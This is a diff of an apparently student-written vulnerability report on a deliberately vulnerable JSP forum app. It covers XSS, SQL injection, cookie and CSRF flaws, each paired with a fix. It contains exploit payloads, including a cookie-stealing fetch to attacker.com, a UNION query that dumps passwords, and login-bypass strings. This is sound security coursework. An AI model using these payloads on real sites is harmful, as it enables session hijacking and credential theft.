@@ -7,72 +7,150 @@ For the forum using SpotBugs we detected 2 different vulnerabilities:
 - SQLi
 
 
+### 1.1 Forum JSP
+
+For the forum using SpotBugs we detected 2 different vulnerabilities:
+- XSS
+- SQLi
+
 #### 1.1.1. Forum XSS
 
+The same persistent/stored XSS vulnerability exists across three forum-related files — `forum.jsp`, `forumposts.jsp`, and `forumUsersList.jsp`. In all cases, data fetched from the database is printed directly into HTML with no escaping. The attack chain is connected: a payload injected once (via the forum post form or registration) fires on all three pages.
+
+**Vulnerable code:**
+
+`forum.jsp` — post list rendering:
 ```js
 out.print("<td><a href='forumposts.jsp?postid=" + rs.getString("postid") + "'>"
     + rs.getString("title") + "</a></td>");
 
 out.print("<a href='UserDetails.jsp?username=" + rs.getString("user") + "'>"
     + rs.getString("user") + "</a>");
+
+// else branch also affected
+out.print(rs.getString("user"));
 ```
 
-**Exploit:** 
+`forumposts.jsp` — individual post view:
+```js
+out.print("<b style='font-size:22px'>Title:" + rs.getString("title") + "</b>"); 
+out.print("<br/>-  Posted By " + rs.getString("user")); 
+out.print("<br/><br/>Content:<br/>" + rs.getString("content"));
+```
 
-This can be exploited by posting using this as the tittle:
+`forumUsersList.jsp` — users list:
+```js
+out.print("<a href='UserDetails.jsp?username=" + rs.getString("username") + "'>"
+    + rs.getString("username") + "</a>");
+```
 
-`<script>alert('XSS')</script>`
+![Forum XSS SpotBugs1](screenshots/xss/forum_spot1.png)
+![Forum XSS SpotBugs2](screenshots/xss/forum_spot2.png)
+![Forum XSS SpotBugs3](screenshots/xss/forum_spot3.png)
 
-It gets stored in the DB, and every time the forum page loads, it executes for every user. That's persistent/stored XSS.
+**Exploit:**
+
+Post with this as the title in the forum form:
+
+`<script>alert(1)</script>`
+
+It gets stored in the DB and executes for every user that visits any of the three pages. That's persistent/stored XSS. A real attacker would use a payload like:
+
+`<script>fetch('https://attacker.com/steal?c='+document.cookie)</script>`
+
+Which silently sends the victim's session cookie to an external server, allowing session hijacking.
+
+![Forum Simple Exploit](screenshots/xss/forum_simple_exploit.png)
+![Forum Simple Exploit2](screenshots/xss/forum_simple_exploit2.png)
 
 **Fix:**
 
-Import this in order to apply the following changes:
+Import at the top of each affected file:
 
 `<%@page import="org.apache.commons.text.StringEscapeUtils"%>`
 
+`forum.jsp`:
 ```js
-String safeTitle = StringEscapeUtils.escapeHtml4(rs.getString("title"));
-String safePostId = StringEscapeUtils.escapeHtml4(rs.getString("postid"));
+String safeTitle    = StringEscapeUtils.escapeHtml4(rs.getString("title"));
+String safePostId   = StringEscapeUtils.escapeHtml4(rs.getString("postid"));
 String safeUsername = StringEscapeUtils.escapeHtml4(rs.getString("user"));
 
 out.print("<td><a href='forumposts.jsp?postid=" + safePostId + "'>"
     + safeTitle + "</a></td>");
+out.print("<a href='UserDetails.jsp?username=" + safeUsername + "'>"
+    + safeUsername + "</a>");
+// else branch
+out.print(safeUsername);
+```
+
+`forumposts.jsp`:
+```js
+String safeTitle   = StringEscapeUtils.escapeHtml4(rs.getString("title"));
+String safeUser    = StringEscapeUtils.escapeHtml4(rs.getString("user"));
+String safeContent = StringEscapeUtils.escapeHtml4(rs.getString("content"));
+
+out.print("<b style='font-size:22px'>Title:" + safeTitle + "</b>");
+out.print("<br/>- Posted By " + safeUser);
+out.print("<br/><br/>Content:<br/>" + safeContent);
+```
+
+`forumUsersList.jsp`:
+```js
+String safeUsername = StringEscapeUtils.escapeHtml4(rs.getString("username"));
 
 out.print("<a href='UserDetails.jsp?username=" + safeUsername + "'>"
     + safeUsername + "</a>");
 ```
 
+![Forum XSS Fix](screenshots/xss/forum_fix.png)
+
+---
 
 #### 1.1.2. Forum SQLi
 
+The same SQLi vulnerability exists across two forum files — `forum.jsp` and `forumposts.jsp`.
+
+**Vulnerable code:**
+
+`forum.jsp` — INSERT statement:
 ```js
 stmt.executeUpdate("INSERT into posts(content,title,user) values ('"
     + content + "','" + title + "','" + user + "')");
 ```
 
-This happens content, title, and user all come directly from request.getParameter() — raw user input concatenated into SQL. Classic SQLi.
-
-**Exploit:** 
-
-This can be exploited by using this as the form tittle:
-
-`test', 'x', 'x'); DROP TABLE posts; --`
-
-**Fix:**
-
-To fix this code, we should replace this block:
-
+`forumposts.jsp` — SELECT statement:
 ```js
-if(con != null && !con.isClosed()) {
-    Statement stmt = con.createStatement();   
-    stmt.executeUpdate("INSERT into posts(content,title,user) values ('"
-        + content + "','" + title + "','" + user + "')");
-    out.print("Successfully posted");
-}
+rs = stmt.executeQuery("select * from posts where postid=" + postid);
 ```
 
-With prepared statements, like this: 
+In both cases raw user input is concatenated directly into the SQL query.
+
+![Forum SQLI](screenshots/sqli/forum_sqli1.png)
+
+**Exploit for `forum.jsp`:**
+
+Using this as the title field:
+
+`test','hacker'), ('injected content','injected title','hacker2'); --`
+
+Produces:
+
+```sql
+INSERT into posts(content,title,user) values ('as','test','hacker'), ('injected content','injected title','hacker2');
+```
+
+This inserts a completely fake post attributed to a non-existent user, entirely bypassing the session-based user assignment.
+
+![Forum SQLI Simple Exploit](screenshots/sqli/forum_sqli_simple_exploit.png)
+
+**Exploit for `forumposts.jsp`:**
+
+https://localhost:8081/vulnerability/forumposts.jsp?postid=1 OR 1=1
+https://localhost:8081/vulnerability/forumposts.jsp?postid=1 UNION SELECT null,username,password,null FROM users--
+
+The second payload dumps usernames and passwords directly from the users table.
+
+**Fix for `forum.jsp`:**
 
 ```js
 if(con != null && !con.isClosed()) {
@@ -86,59 +164,15 @@ if(con != null && !con.isClosed()) {
     );
     ps.setString(1, content);
     ps.setString(2, title);
-    ps.setString(3, safeUser); // use session, not request param
+    ps.setString(3, safeUser);
     ps.executeUpdate();
     out.print("Successfully posted");
 }
 ```
 
-#### 1.1.3. Forum Cookies
- 
+**Fix for `forumposts.jsp`:**
 
-
-
-### 1.2 ForumPosts jSP
-
-#### 1.2.1. ForumPosts XSS
-
-
-```js
-out.print("<b style='font-size:22px'>Title:" + rs.getString("title") + "</b>"); 
-out.print("<br/>-  Posted By " + rs.getString("user")); 
-out.print("<br/><br/>Content:<br/>" + rs.getString("content"));
-```
-
-All three fields (title, user, content) printed raw from DB. If someone stored `<script>alert(1)</script>` as content via forum.jsp, it executes here.
-
-**Fix:**
-
-```js
-String safeTitle   = StringEscapeUtils.escapeHtml4(rs.getString("title"));
-String safeUser    = StringEscapeUtils.escapeHtml4(rs.getString("user"));
-String safeContent = StringEscapeUtils.escapeHtml4(rs.getString("content"));
-
-out.print("<b style='font-size:22px'>Title:" + safeTitle + "</b>");
-out.print("<br/>- Posted By " + safeUser);
-out.print("<br/><br/>Content:<br/>" + safeContent);
-```
-
-#### 1.2.2. ForumPosts SQLi
-
-```js
-rs = stmt.executeQuery("select * from posts where postid=" + postid);
-```
-
-postid comes straight from the URL (?postid=1) with zero sanitization. This is exactly what sqlmap targets in the assignment example.
-
-**Exploit:**
-
-https://localhost:8081/vulnerability/forumposts.jsp?postid=1 OR 1=1
-
-https://localhost:8081/vulnerability/forumposts.jsp?postid=1 UNION SELECT null,username,password,null FROM users--
-
-**Fix:**
-
-Import this in order to apply the following changes:
+Import at the top:
 
 `<%@page import="java.sql.PreparedStatement"%>`
 
@@ -148,61 +182,30 @@ ps.setInt(1, Integer.parseInt(postid));
 ResultSet rs = ps.executeQuery();
 ```
 
-#### 1.2.3. ForumPosts Password Cookies
+![SpotBugs SQLI fix](screenshots/sqli/forum_sqli1_fix.png)
 
+---
 
+#### 1.1.3. Forum Cookies
 
-### 1.3 ForumUsers
+No cookie vulnerabilities specific to the forum files were found. The cookie issues are contained in the login flow covered in section 1.2.3.
 
-#### 1.3.1. ForumUsers XSS
-
-```js
-out.print("<a href='UserDetails.jsp?username=" + rs.getString("username") + "'>"
-    + rs.getString("username") + "</a>");
-```
-
-The page fetches all usernames from the database and renders them directly into HTML:
-No escaping whatsoever. Whatever is stored in the username column gets printed raw into the page's HTML. This means if a username contains HTML or JavaScript, the browser will interpret it as code instead of text.
-
-**Exploit:**
-
-Step 1 — Register an account with a malicious username. Go to the Register page and create an account with this as the username:
-
-`<script>alert('XSS from username')</script>`
-
-Step 2 — Visit the forum users list. Navigate to:
-
-https://localhost:8081/vulnerability/forumUsersList.jsp
-
-
-The browser sees the `<script>` tag and executes it. Every user who visits the forum users list page gets hit. That's what makes this persistent/stored XSS rather than reflected. The payload lives in the database and fires for anyone who loads the page.
-A real attacker wouldn't waste it on alert() — they'd do something like:
- 
-`javascript<script>fetch('https://attacker.com/steal?c='+document.cookie)</script>`
-
-Which silently sends the victim's session cookie to an external server, allowing session hijacking.
-
-**Fix:**
-
-```js
-String safeUsername = StringEscapeUtils.escapeHtml4(rs.getString("username"));
-
-out.print("<a href='UserDetails.jsp?username=" + safeUsername + "'>"
-    + safeUsername + "</a>");
-```
 
 ### 1.2 Login
 
 #### 1.2.1. Login XSS
 
-Several XSS warnings were flagged by SpotBugs across the login-related files. Most are false positives
+Two XSS vulnerabilities were found in `login.jsp`.
 
-The only real XSS vulnerability found in the login pages is in `login.jsp`, where cookie values are read and printed directly into the HTML form fields:
+The first is in the cookie values being read and printed directly into the HTML form fields:
 
 ```java
 out.print(username);
 out.print(password);
 ```
+
+![Login](screenshots/xss/login_spot1.png)
+
 
 These values come from cookies (`username` and `password`) which are set client-side and can be freely modified by an attacker. If a malicious value is stored in those cookies, it gets rendered raw into the page HTML.
 
@@ -214,6 +217,26 @@ Using a browser or ZAP, set the `username` cookie to:
 
 Then visit the login page — the script executes because the cookie value is printed directly into the `value` attribute of the input field without escaping.
 
+![Login](screenshots/xss/login_simple_exploit1.png)
+
+
+The second is the `err` parameter, printed raw from the URL query string:
+
+```java
+if(request.getParameter("err") != null){ out.print(request.getParameter("err")); }
+```
+
+![Login](screenshots/xss/login_spot2.png)
+
+
+This is reflected XSS — an attacker can craft a malicious link:
+
+`https://localhost:8081/login.jsp?err=<script>alert(1)</script>`
+
+![Login](screenshots/xss/login_simple_exploit1.png)
+
+Anyone who clicks it gets the script executed in their browser. Unlike the cookie XSS which requires the attacker to first modify the victim's cookies, this one only requires sending a link.
+
 **Fix:**
 
 Import at the top of `login.jsp`:
@@ -221,8 +244,14 @@ Import at the top of `login.jsp`:
 `<%@page import="org.apache.commons.text.StringEscapeUtils"%>`
 
 ```java
+// cookie values
 out.print(StringEscapeUtils.escapeHtml4(username));
 out.print(StringEscapeUtils.escapeHtml4(password));
+
+// err parameter
+if(request.getParameter("err") != null){ 
+    out.print(StringEscapeUtils.escapeHtml4(request.getParameter("err"))); 
+}
 ```
 
 ---
@@ -247,19 +276,23 @@ rs = stmt.executeQuery("select * from users where username='" + user
 
 Both `user` and `pass` come directly from `request.getParameter()` with no sanitization.
 
+![Login](screenshots/sqli/login_sqli1.png)
+
+
+
 **Exploit:**
 
-Classic authentication bypass — enter this as the username in the login form:
+Classic authentication bypass. entering this as the username in the login form we can login into admin with a random passowrd:
 
-`' OR '1'='1`
+`admin' OR 1=1 --`
 
 Produces:
 
 ```sql
-select * from users where username='' OR '1'='1' and password='...'
+select * from users where username='admin' OR 1=1 --' and password='...'
 ```
 
-This condition is always true, bypassing authentication entirely without knowing any credentials.
+The `OR 1=1` condition is always true and the `--` comments out the rest of the query including the password check, granting access to the admin account without knowing the password.
 
 **Fix for `AdminLogin`:**
 
@@ -309,6 +342,9 @@ Cookie username = new Cookie("username", user);
 Cookie password = new Cookie("password", pass);
 ```
 
+![Login](screenshots/cookies/login_cookies.png)
+
+
 Three problems:
 
 1. **No `HttpOnly` flag** — cookies are accessible via `document.cookie` in JavaScript, meaning any XSS vulnerability can steal them directly
@@ -347,6 +383,9 @@ privilege.setSecure(true);
 response.addCookie(privilege);
 ```
 
+![Login](screenshots/cookies/login_full_fix.png)
+
+
 ### 1.3 Password Recovery
 
 #### 1.3.1. Password Recovery XSS
@@ -358,6 +397,10 @@ out.print("Hello " + rs.getString("username") + ", <b class='success'> Your Pass
 ```
 
 If a malicious username was stored in the DB (e.g. via a crafted registration), it would execute here when the password recovery page renders it.
+
+
+![ForgotPassword](screenshots/xss/forgot_password_spot1.png)
+
 
 **Exploit:**
 
@@ -395,6 +438,8 @@ rs = stmt.executeQuery("select * from users where username='"
 
 Both `username` and `secret` come directly from POST parameters with no sanitization.
 
+![ForgotPassword](screenshots/sqli/forgotpassword_sqli1.png)
+
 **Vulnerable code in `changepassword.jsp`:**
 
 ```java
@@ -403,19 +448,16 @@ stmt.executeUpdate("Update users set password='" + pass + "' where id=" + id);
 
 `pass` comes from `request.getParameter("password")` and is concatenated directly. `id` comes from the session so it is not injectable, but `pass` is enough.
 
+![ForgotPassword](screenshots/sqli/changepassword_sqli1.png)
+
 **Exploit for `forgotpassword.jsp`:**
 
-Enter this as the username in the recovery form:
+Enter this in the recovery form:
 
-`' OR '1'='1`
+username: admin
+secret: ' OR '1'='1
 
-Produces:
-
-```sql
-select * from users where username='' OR '1'='1' and secret='...'
-```
-
-This returns the first user in the DB, bypassing the secret question entirely.
+This returns the admin password
 
 **Exploit for `changepassword.jsp`:**
 
@@ -490,6 +532,8 @@ stmt.executeUpdate("Update users set email='" + email + "' where id=" + id);
 
 `info` and `email` come directly from `request.getParameter()`. `id` comes from the session so it is not injectable, but the other two parameters are enough.
 
+![ChangeInfo](screenshots/sqli/changeinfo_sqli1.png)
+
 **Exploit:**
 
 Enter this as the info field:
@@ -560,6 +604,9 @@ An attacker hosts this malicious page:
 
 If a logged-in victim visits this page, the form auto-submits silently. The browser includes the victim's session cookies automatically and the server processes it as a legitimate password change.
 
+![ForgotPassowrdCSFR](screenshots/csfr/forgotpassword_csfr.png)
+
+
 #### Fix — Synchronization Token
 
 The synchronization token scheme works as follows:
@@ -596,10 +643,14 @@ if(submittedToken == null || !submittedToken.equals(csrfToken)) {
     session.setAttribute("csrfToken", java.util.UUID.randomUUID().toString());
 }
 ```
+![ChangePasswordFulLFix](screenshots/csfr/change_password_full_fix.png)
+
 
 ---
 
 ### 2.2 Change Info
+
+NAO CONSEGUI TIRAR PRINTS PQ ZAP TA MORTO
 
 #### Attack
 
@@ -654,6 +705,9 @@ if(submittedToken == null || !submittedToken.equals(csrfToken)) {
     session.setAttribute("csrfToken", java.util.UUID.randomUUID().toString());
 }
 ```
+
+![ChangeInfoFullFix](screenshots/csfr/change_info_full_fix.png)
+
 
 ## 3. Other Vulnerabilities
 
